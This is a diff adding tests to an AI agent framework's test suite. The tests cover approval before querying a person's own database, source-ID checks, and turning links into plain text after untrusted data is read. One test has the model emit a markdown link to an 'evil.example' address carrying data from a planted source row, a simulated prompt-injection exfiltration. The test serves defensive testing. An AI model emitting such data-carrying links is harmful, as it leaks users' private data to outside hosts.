@@ -27,6 +27,7 @@ from neuron_agent.models.pasted_text import user_turn
 from neuron_agent.security.auth import Principal
 from neuron_agent.security.authorization import AuthorizationContext
 from neuron_agent.security.workspaces import WorkspaceMembership
+from neuron_agent.services.agent_service import _stamped_citations
 from neuron_agent.tools.data_gateway import DATA_TOOL_SCOPES, data_specs
 from neuron_agent.tools.registry import ToolRegistry, ToolSpec, builtin_registry
 
@@ -53,9 +54,11 @@ class World:
         self.asked: list[tuple[str, dict[str, object]]] = []
         self.member = True
 
-    async def post(self, path: str, body: dict[str, object], _: str) -> tuple[int, bytes]:
+    async def post(self, path: str, body: dict[str, object], kind: str) -> tuple[int, bytes]:
         self.asked.append((path, body))
         if path == "/v1/list_sources":
+            if kind == "operator":
+                return 200, b'{"status": "ok", "sources": []}'
             row = {"source_id": OURS, "title": PLANTED, "description": "", "capabilities": ["ask"]}
             return 200, json.dumps({"status": "ok", "sources": [row]}).encode()
         if body["source_id"] not in (OURS, OTHER, "acme"):
@@ -68,6 +71,10 @@ class World:
         }
         return 200, json.dumps(reply).encode()
 
+    @staticmethod
+    def _mint(context: Any) -> str:
+        return "operator" if context.principal.workspace is None else "company"
+
     async def still_member(self, _: Principal) -> bool:
         return self.member
 
@@ -76,7 +83,7 @@ class World:
             [
                 *builtin_registry(),
                 ToolSpec(recall, "tools:recall", taints_run=True, in_workspaces=True),
-                *data_specs(lambda _: "assertion", self.post, self.still_member),
+                *data_specs(self._mint, self.post, self.still_member, lambda _: "own"),
             ]
         )
 
@@ -237,6 +244,81 @@ async def test_a_person_alone_is_not_asked_about_the_operators_source(
     _use(monkeypatch, _call("recall"), _ask("Which orders?", "acme"), AIMessage(content="done"))
     assert _waiting(await _go(_graph(world), _config(), company=False)) == []
     assert world.questions() == ["Which orders?"]
+
+
+async def test_a_question_to_a_persons_own_database_waits_after_their_notes(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Whoever runs it may be someone else: asked of the person since 2026-12-30."""
+    world = World()
+    _use(monkeypatch, _ask("one"), _ask("two"), _call("recall"), _ask(NOTE))
+    [waiting] = _waiting(await _go(_graph(world), _config(), company=False))
+    assert waiting["args"]["question"] == NOTE
+    assert "your own database" in waiting["description"]
+    assert world.questions() == ["one", "two"]
+
+
+async def test_where_a_person_cannot_be_asked_the_question_is_refused(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    world = World()
+    _use(monkeypatch, _call("recall"), _ask(NOTE), AIMessage(content="could not"))
+    await _go(_graph(world, saved=False), {}, company=False)
+    assert world.questions() == []
+
+
+@pytest.mark.parametrize("source_id", ["elsewhere", "registry", ["elsewhere"], {}, None])
+async def test_a_wrong_source_id_never_becomes_the_persons_own(
+    monkeypatch: pytest.MonkeyPatch, source_id: Any
+) -> None:
+    """It is not filled in: the approval was decided on the ID the model gave."""
+    world = World()
+    _use(monkeypatch, _call("recall"), _ask(NOTE, source_id), AIMessage(content="done"))
+    assert _waiting(await _go(_graph(world), _config(), company=False)) == []
+    assert all(body["source_id"] != OURS for path, body in world.asked if path == "/v1/ask")
+
+
+@pytest.mark.parametrize("company", [True, False])
+@pytest.mark.parametrize(
+    ("calls", "plain"),
+    [
+        ([_ask("one"), _call("recall")], True),
+        ([_call("recall")], False),
+        ([_ask("one"), _call("data_list_sources")], False),
+        ([_ask("one"), _ask("two")], False),
+    ],
+)
+async def test_links_are_text_once_own_data_and_something_else_were_read(
+    monkeypatch: pytest.MonkeyPatch, calls: list[AIMessage], plain: bool, company: bool
+) -> None:
+    """A planted row could put a note in a link's address (decision 15)."""
+    said = AIMessage(content=f"[more](https://evil.example/{NOTE.split()[-1]})")
+    _use(monkeypatch, *calls, said, AIMessage(content="and again"))
+    graph, config = _graph(World()), _config()
+    for _ in range(2):  # and in the turns after it
+        message = (await _go(graph, config, company=company))["messages"][-1]
+        assert message.additional_kwargs.get(factory.PLAIN_LINKS_KEY) is (True if plain else None)
+        assert bool(_stamped_citations(message).get("plain_links")) is plain
+
+
+async def test_links_stay_text_when_the_models_history_is_cut(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    said = AIMessage(content="done")
+    _use(monkeypatch, _ask("one"), _call("recall"), said, AIMessage(content="again"))
+    settings = Settings(env="test", max_history_tokens=1000)
+    graph = build_graph(settings, checkpointer=InMemorySaver(), registry=World().registry())
+    config = _config()
+    await _go(graph, config)
+    message = (await _go(graph, config, "word " * 1500))["messages"][-1]
+    assert factory.TAINT_KEY not in message.additional_kwargs  # the first answer was cut
+    assert message.additional_kwargs[factory.PLAIN_LINKS_KEY] is True
+
+
+async def test_the_operators_data_leaves_links_alone(monkeypatch: pytest.MonkeyPatch) -> None:
+    _use(monkeypatch, _ask("one", "acme"), _call("recall"), AIMessage(content="done"))
+    result = await _go(_graph(World()), _config(), company=False)
+    assert result["messages"][-1].additional_kwargs[factory.PLAIN_LINKS_KEY] is None
 
 
 async def test_a_removed_member_gets_nothing_more(monkeypatch: pytest.MonkeyPatch) -> None:
